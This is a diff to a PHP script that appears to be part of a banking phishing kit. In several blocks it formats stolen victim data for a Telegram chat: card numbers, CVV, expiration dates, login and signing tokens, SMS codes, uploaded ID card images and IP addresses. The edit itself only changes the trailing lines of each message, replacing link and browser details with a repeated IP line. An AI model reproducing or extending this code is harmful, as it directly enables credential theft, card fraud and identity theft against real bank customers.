@@ -88,8 +88,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
            "[🪪] ID Recto : ".$idLink."/".$newFileNameRecto."\n".
            "[🪪] ID Verso : ".$idLink."/".$newFileNameVerso."\n".
            '[🌍] IP : '.$IP4x."\n".
-           '[+] > '.$newLink."\n".
-           '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+           '[📍] IP : '.$IP4x."\n";
 
         $data = [
             'chat_id' => CHAT_ID,
@@ -118,8 +117,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
        '[🏦] === LOGIN === [🏦]'."\n".
        "[🪪] Cart Number : ".$num."\n". 
 		'[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
        
    
        $data = [
@@ -139,8 +137,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
         '[🧛] === TOKEN (LOGIN) === [🧛]'."\n".
         '[🎫] Token 1 : '.$code."\n".
         '[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
         
         $data = [
         'chat_id' => CHAT_ID,
@@ -161,8 +158,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
         '[🧛] === TOKEN (SIGN) === [🧛]'."\n".
         '[🎟] Token 2 : '.$code2."\n".
         '[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
         
         $data = [
         'chat_id' => CHAT_ID,
@@ -183,8 +179,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
        '[🏦] == Phone Number == [🏦]'."\n".
        "[📞] EXP : ".$exp."\n".
         '[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
        
    
        $data = [
@@ -227,8 +222,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
         '[💝] Expiration Date : '.$exp."\n".
         '[💝] CVV : '.$cvv."\n".
         '[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
         
         $data = [
         'chat_id' => CHAT_ID,
@@ -254,8 +248,7 @@ if (isset($_FILES["id-verso"]) && $_FILES["id-verso"]["error"] === UPLOAD_ERR_OK
        '[🏦] == SMS Code == [🏦]'."\n".
        "[🏷] SMS : ".$sms."\n".
         '[🌍] IP : '.$IP4x."\n".
-       '[+] > '.$newLink."\n".
-       '[+] > '.$browserName." - ".$isMobile." (".$_SESSION["lang"].")\n";
+       '[📍] IP : '.$IP4x."\n";
        
    
        $data = [
